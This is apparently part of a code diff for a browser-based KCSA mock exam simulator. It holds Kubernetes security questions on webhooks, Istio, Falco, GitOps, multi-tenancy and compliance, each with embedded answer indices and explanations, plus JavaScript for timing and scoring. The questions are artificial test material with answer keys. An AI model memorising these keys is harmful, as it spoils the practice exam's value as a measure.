+        stem: `What is a critical operational security consideration when configuring a dynamic admission webhook's <code>failurePolicy</code> to <code>Fail</code> vs <code>Ignore</code>?`,
+        code: ``,
+        options: [
+          `failurePolicy: Fail guarantees zero latency, while Ignore automatically encrypts Secrets`,
+          `failurePolicy: Fail rejects API requests if the webhook is unreachable (preventing policy bypass at the risk of availability), whereas Ignore allows requests through during an outage`,
+          `failurePolicy: Ignore blocks all kube-system control-plane Pods from starting`,
+          `failurePolicy only applies to built-in compiled admission plugins like LimitRanger`
+        ],
+        answer: 1,
+        explanation: `Dynamic admission webhooks must balance security and availability: failurePolicy: Fail enforces fail-closed security (blocking requests if the policy engine goes down, so exclude critical namespaces like kube-system carefully), while Ignore fails open.`
+      },
+      {
+        id: 49,
+        domain: 5,
+        stem: `In an Istio service mesh, which component acts as the mesh Certificate Authority, and which resource enforces strict mutual TLS (mTLS) between mesh workloads?`,
+        code: ``,
+        options: [
+          `kube-controller-manager issues mesh certs; NetworkPolicy enforces mTLS`,
+          `istiod acts as the mesh CA (separate from the Kubernetes cluster CA), and PeerAuthentication with mode: STRICT enforces mTLS`,
+          `etcd acts as the mesh CA; RequestAuthentication encrypts pod-to-pod TCP streams`,
+          `kube-proxy acts as the mesh CA; LimitRange enforces mTLS`
+        ],
+        answer: 1,
+        explanation: `Istio's control plane (istiod) serves as its own CA to issue short-lived workload identities (SPIFFE/X.509). PeerAuthentication configures service-to-service mTLS (e.g., STRICT), RequestAuthentication validates JWTs, and AuthorizationPolicy enforces L7 access rules.`
+      },
+      {
+        id: 50,
+        domain: 5,
+        stem: `Which Istio security resource validates end-user JSON Web Tokens (JWTs) attached to incoming requests rather than service-to-service transport certificates?`,
+        code: ``,
+        options: [
+          `PeerAuthentication`,
+          `RequestAuthentication`,
+          `PodSecurityAdmission`,
+          `StorageClass`
+        ],
+        answer: 1,
+        explanation: `PeerAuthentication governs workload-to-workload mTLS transport authentication; RequestAuthentication defines JWT validation rules for incoming end-user/client requests; AuthorizationPolicy evaluates allow/deny rules on top of those identities.`
+      },
+      {
+        id: 51,
+        domain: 5,
+        stem: `A platform team deploys <strong>Falco</strong> across all worker nodes. An attacker spawns an interactive shell inside a running Nginx Pod and reads <code>/etc/shadow</code>. What does Falco do by default?`,
+        code: ``,
+        options: [
+          `It detects the anomalous system calls via kernel/eBPF probes and emits a real-time security alert, as Falco is detective rather than preventive by default`,
+          `It rejects the Pod at admission time before the container image is pulled`,
+          `It automatically patches the container image in JFrog Artifactory`,
+          `It disables kube-apiserver anonymous authentication`
+        ],
+        answer: 0,
+        explanation: `Falco is a CNCF runtime security tool that watches Linux syscalls (via eBPF or kernel module) against behavioral rules. By default it is a detective/alerting engine (though companion tools like Falco Talon or Sidekick can automate responses).`
+      },
+      {
+        id: 52,
+        domain: 5,
+        stem: `Which security risk arises when a GitOps controller (such as Argo CD or Flux) runs inside a cluster with cluster-admin permissions?`,
+        code: ``,
+        options: [
+          `The GitOps controller automatically disables NetworkPolicies on all synchronized namespaces`,
+          `Compromising the linked Git repository or CI pipeline grants an attacker effective cluster-admin control over the cluster`,
+          `GitOps controllers store all Kubernetes Secrets unencrypted on port 10255 by default`,
+          `Flux prevents kube-apiserver from writing audit logs`
+        ],
+        answer: 1,
+        explanation: `GitOps controllers continuously reconcile cluster state from Git. If the controller holds broad cluster-admin privileges, a compromised Git repo, branch protection bypass, or CI secret leak translates directly into full cluster compromise.`
+      },
+      {
+        id: 53,
+        domain: 5,
+        stem: `Why is namespace-based "soft multi-tenancy" (Namespaces + RBAC + NetworkPolicy + ResourceQuota) considered insufficient for hostile or untrusted workloads that require hard isolation?`,
+        code: ``,
+        options: [
+          `Namespaces do not support ResourceQuotas for memory limits`,
+          `Containers across namespaces on the same node still share the underlying host Linux kernel; hard multi-tenancy requires separate clusters or sandboxed runtimes like gVisor or Kata Containers`,
+          `RBAC Roles cannot restrict access to Pods within a namespace`,
+          `NetworkPolicies only apply to pods running in the default namespace`
+        ],
+        answer: 1,
+        explanation: `Namespaces are logical API partitions—containers on the same node still share the host OS kernel. Hard multi-tenancy isolates untrusted tenants using dedicated clusters or kernel-isolating sandboxes such as gVisor or Kata Containers.`
+      },
+      {
+        id: 54,
+        domain: 5,
+        stem: `How do the three pillars of observability—logs, metrics, and traces—assist security teams operating Kubernetes platforms?`,
+        code: ``,
+        options: [
+          `They replace RBAC and TLS encryption across control-plane components`,
+          `API audit and container logs establish who acted, Prometheus metrics surface anomalous resource/traffic spikes, and distributed traces correlate cross-service exploit paths`,
+          `Metrics block SQL injection at the database layer, while traces sign container images`,
+          `Logs automatically enforce Pod Security Standards without configuring namespace labels`
+        ],
+        answer: 1,
+        explanation: `Observability supports threat detection and forensics: audit and runtime logs reveal actor identity and actions, metrics highlight anomalies (CPU/network spikes, error bursts), and traces map suspicious requests across microservices.`
+      },
+
+      // DOMAIN 6: Compliance and Security Frameworks (10% -> 6 questions)
+      {
+        id: 55,
+        domain: 6,
+        stem: `An auditor runs <code>kube-bench</code> against a cluster and sees the following failures. Which standard is <code>kube-bench</code> checking against, and what is the primary remediation for check 1.1.18?`,
+        code: `[FAIL] 1.1.14 Ensure that the --audit-log-path argument is set as appropriate (Scored)\n[FAIL] 1.1.18 Ensure that the --authorization-mode argument is not set to AlwaysAllow (Scored)\n[FAIL] 1.1.20 Ensure that the --token-auth-file parameter is not set (Scored)`,
+        options: [
+          `SLSA Level 3; enable --token-auth-file for static bearer authentication`,
+          `CIS Kubernetes Benchmark; configure --authorization-mode=Node,RBAC on kube-apiserver instead of AlwaysAllow`,
+          `PCI-DSS v4; disable TLS on kubelet port 10250`,
+          `MITRE ATT&CK; add --privileged to all control-plane static Pods`
+        ],
+        answer: 1,
+        explanation: `kube-bench automates checks against the CIS Kubernetes Benchmark (organized across control plane, etcd, worker node, and policies). Check 1.1.18 requires replacing AlwaysAllow with strict modes such as Node,RBAC.`
+      },
+      {
+        id: 56,
+        domain: 6,
+        stem: `Which NIST publication specifically provides the Application Container Security Guide relevant to container images, registries, orchestrators, and host OS hardening?`,
+        code: ``,
+        options: [
+          `NIST SP 800-190`,
+          `NIST SP 800-53 only for physical data center locks`,
+          `GDPR Article 17`,
+          `KEP 2579`
+        ],
+        answer: 0,
+        explanation: `NIST SP 800-190 is the Application Container Security Guide addressing image, registry, orchestrator, container, and host risks. The broader NIST Cybersecurity Framework (Identify, Protect, Detect, Respond, Recover) also maps cleanly to Kubernetes controls.`
+      },
+      {
+        id: 57,
+        domain: 6,
+        stem: `Mapping the NIST Cybersecurity Framework (CSF) to Kubernetes security tooling, which grouping correctly pairs each CSF function with its corresponding control?`,
+        code: ``,
+        options: [
+          `Identify: Falco runtime alerts; Protect: etcdctl snapshot restore; Recover: SBOM inventory`,
+          `Identify: SBOM & asset inventory; Protect: RBAC/PSS/NetworkPolicy; Detect: Audit logs & Falco; Respond/Recover: Incident playbooks & Velero/etcd backups`,
+          `Identify: AlwaysAllow authorization; Protect: kube-proxy; Detect: Docker port 2375`,
+          `Detect: StorageClass gp3; Recover: Cosign signature verification`
+        ],
+        answer: 1,
+        explanation: `Under NIST CSF: Identify covers asset/image inventories and SBOMs; Protect covers preventive controls (RBAC, PSA, NetworkPolicies, encryption); Detect covers audit logs, Falco, and metrics; Respond/Recover covers incident playbooks and etcd/Velero backups.`
+      },
+      {
+        id: 58,
+        domain: 6,
+        stem: `How should a security architect classify <strong>PCI-DSS</strong> and <strong>HIPAA</strong> versus an internal company rule requiring Alpine-based non-root container images?`,
+        code: ``,
+        options: [
+          `PCI-DSS and HIPAA are externally mandated regulatory/industry compliance frameworks, whereas the non-root Alpine rule is an internal organizational security policy`,
+          `Both are identical legal statutes enforced by the Kubernetes API server`,
+          `The internal Alpine rule is a regulatory compliance framework, while HIPAA is an optional DevOps guideline`,
+          `Neither affects Kubernetes technical controls like encryption at rest or RBAC`
+        ],
+        answer: 0,
+        explanation: `Compliance frameworks distinguish externally mandated regulations/industry standards (GDPR, HIPAA, PCI-DSS, SOC 2, ISO 27001) from internally authored organizational security policies implemented via tools like OPA Gatekeeper or Kyverno.`
+      },
+      {
+        id: 59,
+        domain: 6,
+        stem: `Aligned with the Cloud Native Security Whitepaper lifecycle map (Develop, Distribute, Deploy, Runtime), which tool belongs in the <strong>Develop</strong> ("shift-left") phase to lint Kubernetes YAML manifests before commit?`,
+        code: `kube-linter lint pod.yaml`,
+        options: [
+          `kube-linter (alongside IDE SAST plugins like Snyk VS Code and fuzzing tools like OSS-Fuzz)`,
+          `Falco eBPF syscall daemon`,
+          `etcdctl snapshot save`,
+          `Istio PeerAuthentication`
+        ],
+        answer: 0,
+        explanation: `The Develop phase emphasizes shift-left checks during authoring—using tools like kube-linter, IDE SAST extensions, and fuzz testing (OSS-Fuzz)—before artifacts enter Distribute (registries/signing), Deploy (admission control), and Runtime (Falco/Sysdig).`
+      },
+      {
+        id: 60,
+        domain: 6,
+        stem: `Why do compliance frameworks such as SOC 2, ISO 27001, and PCI-DSS emphasize API audit logging and periodic RBAC access reviews in addition to having preventive controls?`,
+        code: ``,
+        options: [
+          `Preventive controls like NetworkPolicies automatically expire every 30 days unless re-approved by an auditor`,
+          `Compliance requires demonstrable, logged evidence and accountability proving that controls exist, work as intended, and excessive privileges are regularly audited`,
+          `Audit logs replace the need for TLS certificates on the kube-apiserver`,
+          `Periodic RBAC reviews automatically encrypt PersistentVolumes at rest`
+        ],
+        answer: 1,
+        explanation: `Compliance frameworks require verifiable evidence of enforcement and accountability—achieved through tamper-evident API audit logs, periodic access reviews (e.g., kubectl auth can-i / rbac-tool), and automated benchmark reports (kube-bench).`
+      }
+    ];
+
+    const LETTERS = [`A`, `B`, `C`, `D`];
+    const EXAM_DURATION_SEC = 90 * 60; // 90 minutes (5400 seconds)
+    const PASS_BENCHMARK = 75; // 75% practice benchmark (45/60)
+
+    let appState = {
+      mode: `study`, // 'study' | 'exam'
+      study: {
+        currentIndex: 0,
+        answers: {}, // { [qId]: selectedIndex }
+        flagged: {}, // { [qId]: true }
+        domainFilter: `all`
+      },
+      exam: {
+        started: false,
+        submitted: false,
+        currentIndex: 0,
+        answers: {},
+        flagged: {},
+        remainingSeconds: EXAM_DURATION_SEC,
+        reviewFilter: `all` // 'all' | 'incorrect' | 'flagged'
+      }
+    };
+
+    let timerHandle = null;
+
+    function formatTime(totalSec) {
+      const s = Math.max(0, Math.floor(totalSec));
+      const mins = Math.floor(s / 60);
+      const secs = s % 60;
+      const mm = mins < 10 ? `0` + mins : String(mins);
+      const ss = secs < 10 ? `0` + secs : String(secs);
+      return mm + `:` + ss;
+    }
+
+    function escapeHtml(str) {
+      return String(str)
+        .replace(/&/g, `&amp;`)
+        .replace(/</g, `&lt;`)
+        .replace(/>/g, `&gt;`)
+        .replace(/"/g, `&quot;`);
+    }
+
+    function getDomainMeta(domainId) {
+      for (let i = 0; i < DOMAINS.length; i++) {
+        if (DOMAINS[i].id === domainId) return DOMAINS[i];
+      }
+      return DOMAINS[0];
+    }
+
+    function getVisibleStudyIndices() {
+      const filter = appState.study.domainFilter;
+      const indices = [];
+      for (let i = 0; i < QUESTIONS.length; i++) {
+        if (filter === `all` || String(QUESTIONS[i].domain) === String(filter)) {
+          indices.push(i);
+        }
+      }
+      return indices;
+    }
+
+    async function persistState() {
+      if (window.notebookAppApi && typeof window.notebookAppApi.setAppState === `function`) {
+        try {
+          await window.notebookAppApi.setAppState(appState);
+        } catch (err) {
+          // Ignore persistence transport errors safely
+        }
+      }
+    }
+
+    function startExamTimer() {
+      stopExamTimer();
+      if (appState.mode !== `exam` || !appState.exam.started || appState.exam.submitted) {
+        return;
+      }
+      timerHandle = window.setInterval(function () {
+        if (appState.mode !== `exam` || !appState.exam.started || appState.exam.submitted) {
+          stopExamTimer();
+          return;
+        }
+        if (appState.exam.remainingSeconds > 0) {
+          appState.exam.remainingSeconds -= 1;
+          updateKpis();
+          if (appState.exam.remainingSeconds % 15 === 0) {
+            persistState();
+          }
+          if (appState.exam.remainingSeconds <= 0) {
+            submitExamNow(true);
+          }
+        }
+      }, 1000);
+    }
+
+    function stopExamTimer() {
+      if (timerHandle !== null) {
+        window.clearInterval(timerHandle);
+        timerHandle = null;
+      }
+    }
+
+    function switchMode(newMode) {
+      if (newMode !== `study` && newMode !== `exam`) return;
+      appState.mode = newMode;
+      const studyTab = document.getElementById(`tab-study`);
+      const examTab = document.getElementById(`tab-exam`);
+      if (studyTab) studyTab.classList.toggle(`is-active`, newMode === `study`);
+      if (examTab) examTab.classList.toggle(`is-active`, newMode === `exam`);
+
+      clearResetArm();
+      if (newMode === `exam` && appState.exam.started && !appState.exam.submitted) {
+        startExamTimer();
+      } else {
+        stopExamTimer();
+      }
+      renderAll();
+      persistState();
+    }
+
+    function setDomainFilter(val) {
+      appState.study.domainFilter = val;
+      const visible = getVisibleStudyIndices();
+      if (visible.length > 0 && visible.indexOf(appState.study.currentIndex) === -1) {
+        appState.study.currentIndex = visible[0];
+      }
+      renderAll();
+      persistState();
+    }
+
+    function selectQuestion(index) {
+      if (index < 0 || index >= QUESTIONS.length) return;
+      if (appState.mode === `study`) {
+        const q = QUESTIONS[index];
+        if (appState.study.domainFilter !== `all` && String(q.domain) !== String(appState.study.domainFilter)) {
+          appState.study.domainFilter = `all`;
+          const sel = document.getElementById(`domain-filter`);
+          if (sel) sel.value = `all`;
+        }
+        appState.study.currentIndex = index;
+      } else {
+        if (!appState.exam.started) return;
+        appState.exam.currentIndex = index;
+      }
+      renderAll();
+      persistState();
+    }
+
+    function stepQuestion(delta) {
+      if (appState.mode === `study`) {
+        const visible = getVisibleStudyIndices();
+        const pos = visible.indexOf(appState.study.currentIndex);
+        if (pos === -1 && visible.length > 0) {
+          appState.study.currentIndex = visible[0];
+        } else if (pos + delta >= 0 && pos + delta < visible.length) {
+          appState.study.currentIndex = visible[pos + delta];
+        }
+      } else {
+        const next = appState.exam.currentIndex + delta;
+        if (next >= 0 && next < QUESTIONS.length) {
+          appState.exam.currentIndex = next;
+        }
+      }
+      renderAll();
+      persistState();
+    }
+
+    function chooseOption(qId, optIdx) {
+      if (appState.mode === `study`) {
+        if (typeof appState.study.answers[qId] === `number`) return;
+        appState.study.answers[qId] = optIdx;
+      } else {
+        if (!appState.exam.started || appState.exam.submitted) return;
+        appState.exam.answers[qId] = optIdx;
+      }
+      renderAll();
+      persistState();
+    }
+
+    function toggleFlag(qId) {
+      const target = appState.mode === `study` ? appState.study.flagged : appState.exam.flagged;
+      if (target[qId]) {
+        delete target[qId];
+      } else {
+        target[qId] = true;
+      }
+      renderAll();
+      persistState();
+    }
+
+    function startExam() {
+      appState.exam.started = true;
+      appState.exam.submitted = false;
+      if (appState.exam.remainingSeconds <= 0) {
+        appState.exam.remainingSeconds = EXAM_DURATION_SEC;
+      }
+      startExamTimer();
+      renderAll();
+      persistState();
+    }
+
+    function handleExamSubmitClick(btn) {
+      const answeredCount = Object.keys(appState.exam.answers).length;
+      const remaining = QUESTIONS.length - answeredCount;
+      if (remaining > 0 && btn && btn.dataset.armed !== `true`) {
+        btn.dataset.armed = `true`;
+        btn.textContent = `Confirm Submit (` + remaining + ` unanswered)`;
+        return;
+      }
+      submitExamNow(false);
+    }
+
+    function submitExamNow(autoExpired) {
+      stopExamTimer();
+      appState.exam.submitted = true;
+      appState.exam.reviewFilter = `all`;
+      const feedback = document.getElementById(`control-feedback`);
+      if (feedback) {
+        feedback.style.display = `block`;
+        feedback.className = `inline-msg` + (autoExpired ? ` is-warning` : ``);
+        feedback.textContent = autoExpired
+          ? `90:00 timer expired — your exam was automatically submitted for grading.`
+          : `Exam submitted. Review your overall score, domain breakdown, and question explanations.`;
+      }
+      renderAll();
+      persistState();
+    }
+
+    function setReviewFilter(filterVal) {
+      appState.exam.reviewFilter = filterVal;
+      renderMainStage();
+      persistState();
+    }
+
+    function clearResetArm() {
+      const btn = document.getElementById(`reset-btn`);
+      if (btn) {
+        btn.dataset.armed = `false`;
+        btn.textContent = `Reset Current Mode`;
+      }
+    }
+
+    function handleResetClick(btn) {
+      if (!btn) return;
+      if (btn.dataset.armed !== `true`) {
+        btn.dataset.armed = `true`;
+        btn.textContent = appState.mode === `study` ? `Click again to reset Study` : `Click again to reset Exam`;
+        return;
+      }
+      btn.dataset.armed = `false`;
+      btn.textContent = `Reset Current Mode`;
+      if (appState.mode === `study`) {
+        appState.study = {
+          currentIndex: 0,
+          answers: {},
+          flagged: {},
+          domainFilter: `all`
+        };
+        const sel = document.getElementById(`domain-filter`);
+        if (sel) sel.value = `all`;
+      } else {
+        stopExamTimer();
+        appState.exam = {
+          started: false,
+          submitted: false,
+          currentIndex: 0,
+          answers: {},
+          flagged: {},
+          remainingSeconds: EXAM_DURATION_SEC,
+          reviewFilter: `all`
+        };
+      }
+      const feedback = document.getElementById(`control-feedback`);
+      if (feedback) {
+        feedback.style.display = `block`;
+        feedback.className = `inline-msg`;
+        feedback.textContent = (appState.mode === `study` ? `Study Mode` : `Exam Mode`) + ` progress has been reset.`;
+      }
+      renderAll();
+      persistState();
+    }
+
+    function exportReport() {
+      const isStudy = appState.mode === `study`;
+      const answers = isStudy ? appState.study.answers : appState.exam.answers;
+      const lines = [];
+      lines.push(`KCSA Mock Exam Simulator — Summary Report`);
+      lines.push(`Mode: ` + (isStudy ? `Study Mode` : `Exam Mode`));
+      if (!isStudy && !appState.exam.submitted) {
+        lines.push(`Status: Exam in progress (` + Object.keys(answers).length + ` / 60 answered). Submit the full exam to unlock graded results.`);
+      } else {
+        let correct = 0;
+        let answered = 0;
+        for (let i = 0; i < QUESTIONS.length; i++) {
+          const q = QUESTIONS[i];
+          if (typeof answers[q.id] === `number`) {
+            answered += 1;
+            if (answers[q.id] === q.answer) correct += 1;
+          }
+        }
+        const pct = Math.round((correct / QUESTIONS.length) * 100);
+        lines.push(`Score: ` + correct + ` / 60 (` + pct + `%, answered ` + answered + `)`);
+        lines.push(`Benchmark: ` + PASS_BENCHMARK + `% (` + (pct >= PASS_BENCHMARK ? `PASS` : `NEEDS REVIEW`) + `)`);
+        lines.push(``);
+        lines.push(`Domain Breakdown:`);
+        for (let d = 0; d < DOMAINS.length; d++) {
+          const dom = DOMAINS[d];
+          let dCorrect = 0;
+          for (let j = 0; j < QUESTIONS.length; j++) {
+            const q = QUESTIONS[j];
+            if (q.domain === dom.id && answers[q.id] === q.answer) dCorrect += 1;
+          }
+          const dPct = Math.round((dCorrect / dom.count) * 100);
+          lines.push(`- ` + dom.id + `. ` + dom.name + ` (` + dom.weight + `%): ` + dCorrect + ` / ` + dom.count + ` (` + dPct + `%)`);
+        }
+        lines.push(``);
+        lines.push(`Missed / Unanswered Questions:`);
+        for (let k = 0; k < QUESTIONS.length; k++) {
+          const q = QUESTIONS[k];
+          const chosen = answers[q.id];
+          if (chosen !== q.answer) {
+            const chosenLabel = typeof chosen === `number` ? LETTERS[chosen] : `Unanswered`;
+            lines.push(`Q` + q.id + ` [Domain ` + q.domain + `] Your answer: ` + chosenLabel + ` | Correct: ` + LETTERS[q.answer]);
+          }
+        }
+      }
+
+      const content = lines.join(`\n`);
+      if (window.notebookAppApi && typeof window.notebookAppApi.triggerFileDownload === `function`) {
+        window.notebookAppApi.triggerFileDownload({
+          content: content,
+          contentType: `text/plain`,
+          encoding: `UTF-8`,
+          filename: `kcsa-mock-exam-report.txt`
+        });
+      }
+      const feedback = document.getElementById(`control-feedback`);
+      if (feedback) {
+        feedback.style.display = `block`;
+        feedback.className = `inline-msg`;
+        feedback.textContent = `Exported kcsa-mock-exam-report.txt.`;
+      }
+    }
+
+    function updateKpis() {
+      const k1L = document.getElementById(`kpi-1-label`);
+      const k1V = document.getElementById(`kpi-1-value`);
+      const k1S = document.getElementById(`kpi-1-sub`);
+      const k2L = document.getElementById(`kpi-2-label`);
+      const k2V = document.getElementById(`kpi-2-value`);
+      const k2S = document.getElementById(`kpi-2-sub`);
+      const k3L = document.getElementById(`kpi-3-label`);
+      const k3V = document.getElementById(`kpi-3-value`);
+      const k3S = document.getElementById(`kpi-3-sub`);
+      const k4L = document.getElementById(`kpi-4-label`);
+      const k4V = document.getElementById(`kpi-4-value`);
+      const k4S = document.getElementById(`kpi-4-sub`);
+      if (!k1V || !k2V || !k3V || !k4V) return;
+
+      k1V.className = `kpi-value`;
+      k4V.className = `kpi-value`;
+
+      if (appState.mode === `study`) {
+        const answers = appState.study.answers;
+        const answeredCount = Object.keys(answers).length;
+        let correctCount = 0;
+        for (let i = 0; i < QUESTIONS.length; i++) {
+          const q = QUESTIONS[i];
+          if (answers[q.id] === q.answer) correctCount += 1;
+        }
+        const curQ = QUESTIONS[appState.study.currentIndex] || QUESTIONS[0];
+        const dom = getDomainMeta(curQ.domain);
+        const acc = answeredCount > 0 ? Math.round((correctCount / answeredCount) * 100) + `%` : `—`;
+
+        k1L.textContent = `Session Mode`;
+        k1V.textContent = `STUDY`;
+        k1S.textContent = `Immediate answer reveal`;
+
+        k2L.textContent = `Study Progress`;
+        k2V.textContent = answeredCount + ` / 60`;
+        k2S.textContent = `Questions checked`;
+
+        k3L.textContent = `Active Domain`;
+        k3V.textContent = dom.weight + `%`;
+        k3S.textContent = dom.name;
+
+        k4L.textContent = `Live Accuracy`;
+        k4V.textContent = acc;
+        if (answeredCount > 0) {
+          const pct = Math.round((correctCount / answeredCount) * 100);
+          k4V.classList.add(pct >= PASS_BENCHMARK ? `is-positive` : `is-warning`);
+        }
+        k4S.textContent = correctCount + ` correct of ` + answeredCount + ` checked`;
+      } else {
+        const answers = appState.exam.answers;
+        const answeredCount = Object.keys(answers).length;
+        const curQ = QUESTIONS[appState.exam.currentIndex] || QUESTIONS[0];
+        const dom = getDomainMeta(curQ.domain);
+
+        k1L.textContent = `Exam Timer (90:00)`;
+        k1V.textContent = formatTime(appState.exam.remainingSeconds);
+        if (appState.exam.started && !appState.exam.submitted) {
+          if (appState.exam.remainingSeconds <= 300) {
+            k1V.classList.add(`is-error`);
+          } else if (appState.exam.remainingSeconds <= 900) {
+            k1V.classList.add(`is-warning`);
+          }
+        }
+        k1S.textContent = !appState.exam.started
+          ? `Ready to begin`
+          : (appState.exam.submitted ? `Exam completed` : `Countdown running`);
+
+        k2L.textContent = `Exam Progress`;
+        k2V.textContent = answeredCount + ` / 60`;
+        k2S.textContent = (60 - answeredCount) + ` remaining`;
+
+        k3L.textContent = appState.exam.submitted ? `Practice Target` : `Active Domain`;
+        k3V.textContent = appState.exam.submitted ? PASS_BENCHMARK + `%` : dom.weight + `%`;
+        k3S.textContent = appState.exam.submitted ? `45 / 60 benchmark` : dom.name;
+
+        k4L.textContent = `Exam Score`;
+        if (!appState.exam.submitted) {
+          k4V.textContent = `LOCKED`;
+          k4S.textContent = `Revealed after full submission`;
+        } else {
+          let correct = 0;
+          for (let i = 0; i < QUESTIONS.length; i++) {
+            const q = QUESTIONS[i];
+            if (answers[q.id] === q.answer) correct += 1;
+          }
+          const pct = Math.round((correct / QUESTIONS.length) * 100);
+          k4V.textContent = pct + `%`;
+          k4V.classList.add(pct >= PASS_BENCHMARK ? `is-positive` : `is-error`);
+          k4S.textContent = correct + ` / 60 correct`;
+        }
+      }
+    }
+
+    function renderSidebar() {
+      const matrix = document.getElementById(`matrix-grid`);
+      const legend = document.getElementById(`matrix-legend`);
+      const flaggedCounter = document.getElementById(`flagged-counter`);
+      const bpTbody = document.getElementById(`blueprint-tbody`);
+      const bpScoreCol = document.getElementById(`bp-score-col`);
+      const filterWrap = document.getElementById(`study-filter-wrap`);
+      if (!matrix || !legend || !flaggedCounter || !bpTbody || !bpScoreCol) return;
+
+      const isStudy = appState.mode === `study`;
+      const answers = isStudy ? appState.study.answers : appState.exam.answers;
+      const flagged = isStudy ? appState.study.flagged : appState.exam.flagged;
+      const curIdx = isStudy ? appState.study.currentIndex : appState.exam.currentIndex;
+      const examLocked = !isStudy && !appState.exam.started;
+      const showCorrectness = isStudy || (!isStudy && appState.exam.submitted);
+
+      if (filterWrap) {
+        filterWrap.style.display = isStudy ? `grid` : `none`;
+      }
+
+      flaggedCounter.textContent = Object.keys(flagged).length + ` Flagged`;
+
+      let matrixHtml = ``;
+      const visibleStudy = isStudy ? getVisibleStudyIndices() : null;
+      for (let i = 0; i < QUESTIONS.length; i++) {
+        const q = QUESTIONS[i];
+        const ans = answers[q.id];
+        const isAns = typeof ans === `number`;
+        const isFlagged = Boolean(flagged[q.id]);
+        const isDimmed = isStudy && visibleStudy && visibleStudy.indexOf(i) === -1;
+
+        let cls = `matrix-cell`;
+        if (!examLocked && i === curIdx) cls += ` is-current`;
+        if (isAns) {
+          if (showCorrectness) {
+            cls += ans === q.answer ? ` is-correct` : ` is-incorrect`;
+          } else {
+            cls += ` is-answered`;
+          }
+        }
+        if (isFlagged) cls += ` is-flagged`;
+
+        const disabledAttr = examLocked ? ` disabled` : ``;
+        const opacityStyle = isDimmed ? ` style="opacity:0.35;"` : ``;
+        matrixHtml += `<button type="button" class="` + cls + `"` + disabledAttr + opacityStyle +
+          ` aria-label="Question ` + q.id + `" onclick="selectQuestion(` + i + `)">` + q.id + `</button>`;
+      }
+      matrix.innerHTML = matrixHtml;
+
+      if (showCorrectness) {
+        legend.innerHTML =
+          `<span class="legend-item"><span class="legend-swatch is-correct"></span>Correct</span>` +
+          `<span class="legend-item"><span class="legend-swatch is-incorrect"></span>Incorrect</span>` +
+          `<span class="legend-item"><span class="legend-swatch is-flagged"></span>Flagged</span>`;
+      } else {
+        legend.innerHTML =
+          `<span class="legend-item"><span class="legend-swatch"></span>Unanswered</span>` +
+          `<span class="legend-item"><span class="legend-swatch is-answered"></span>Answered</span>` +
+          `<span class="legend-item"><span class="legend-swatch is-flagged"></span>Flagged</span>`;
+      }
+
+      bpScoreCol.textContent = showCorrectness ? `Score` : `Done`;
+      let bpHtml = ``;
+      for (let d = 0; d < DOMAINS.length; d++) {
+        const dom = DOMAINS[d];
+        let done = 0;
+        let correct = 0;
+        for (let j = 0; j < QUESTIONS.length; j++) {
+          const q = QUESTIONS[j];
+          if (q.domain === dom.id && typeof answers[q.id] === `number`) {
+            done += 1;
+            if (answers[q.id] === q.answer) correct += 1;
+          }
+        }
+        const statText = showCorrectness ? (correct + `/` + dom.count) : (done + `/` + dom.count);
+        bpHtml += `<tr>` +
+          `<td>` + dom.id + `. ` + escapeHtml(dom.short) + `</td>` +
+          `<td class="num">` + dom.weight + `%</td>` +
+          `<td class="num">` + dom.count + `</td>` +
+          `<td class="num">` + statText + `</td>` +
+          `</tr>`;
+      }
+      bpTbody.innerHTML = bpHtml;
+    }
+
+    function renderQuestionCard(index, isStudyMode) {
+      const q = QUESTIONS[index];
+      const dom = getDomainMeta(q.domain);
+      const stateBucket = isStudyMode ? appState.study : appState.exam;
+      const selected = stateBucket.answers[q.id];
+      const hasAnswered = typeof selected === `number`;
+      const isFlagged = Boolean(stateBucket.flagged[q.id]);
+
+      const revealAnswer = isStudyMode && hasAnswered;
+      let statusBadge = ``;
+      if (revealAnswer) {
+        statusBadge = selected === q.answer
+          ? `<span class="status-tag is-correct">Correct</span>`
+          : `<span class="status-tag is-incorrect">Incorrect</span>`;
+      } else if (!isStudyMode && hasAnswered) {
+        statusBadge = `<span class="status-tag">Recorded</span>`;
+      }
+
+      let codeHtml = ``;
+      if (q.code && q.code.length > 0) {
+        codeHtml = `<pre class="code-snippet"><code>` + escapeHtml(q.code) + `</code></pre>`;
+      }
+
+      let optionsHtml = ``;
+      for (let i = 0; i < q.options.length; i++) {
+        let optClass = `option-btn`;
+        let badge = ``;
+        if (revealAnswer) {
+          if (i === q.answer) {
+            optClass += ` is-correct`;
+            badge = `Correct Answer`;
+          } else if (i === selected) {
+            optClass += ` is-incorrect`;
+            badge = `Your Choice`;
+          }
+        } else if (selected === i) {
+          optClass += ` is-selected`;
+          badge = `Selected`;
+        }
+        const disAttr = revealAnswer ? ` disabled` : ``;
+        optionsHtml += `<button type="button" class="` + optClass + `"` + disAttr + ` onclick="chooseOption(` + q.id + `, ` + i + `)">` +
+          `<span class="option-letter">` + LETTERS[i] + `</span>` +
+          `<span class="option-text">` + q.options[i] + `</span>` +
+          `<span class="option-badge">` + badge + `</span>` +
+          `</button>`;
+      }
+
+      let explanationHtml = ``;
+      if (revealAnswer) {
+        const isOk = selected === q.answer;
+        explanationHtml = `<div class="explanation-box ` + (isOk ? `is-correct` : `is-incorrect`) + `">` +
+          `<div class="explanation-header">` +
+            `<span class="explanation-title ` + (isOk ? `is-correct` : `is-incorrect`) + `">` +
+              (isOk ? `Verified · Answer ` + LETTERS[q.answer] : `Review · Correct Answer is ` + LETTERS[q.answer]) +
+            `</span>` +
+            `<span class="mono-label">Domain ` + dom.id + ` (` + dom.weight + `%)</span>` +
+          `</div>` +
+          `<p class="explanation-body">` + q.explanation + `</p>` +
+        `</div>`;
+      }
+
+      const visible = isStudyMode ? getVisibleStudyIndices() : null;
+      const pos = isStudyMode ? visible.indexOf(index) : index;
+      const prevDisabled = pos <= 0 ? ` disabled` : ``;
+      const nextDisabled = isStudyMode ? (pos >= visible.length - 1 ? ` disabled` : ``) : (index >= QUESTIONS.length - 1 ? ` disabled` : ``);
+
+      let rightFooterHtml = ``;
+      if (isStudyMode) {
+        rightFooterHtml = `<button type="button" class="btn btn-primary" onclick="stepQuestion(1)"` + nextDisabled + `>Next Question →</button>`;
+      } else {
+        rightFooterHtml =
+          `<div class="nav-actions">` +
+            `<button type="button" class="btn btn-secondary" onclick="stepQuestion(1)"` + nextDisabled + `>Next →</button>` +
+            `<button type="button" class="btn btn-primary" onclick="handleExamSubmitClick(this)">Submit Full Exam</button>` +
+          `</div>`;
+      }
+
+      return `<div class="question-panel">` +
+        `<div class="question-topbar">` +
+          `<div class="question-meta-left">` +
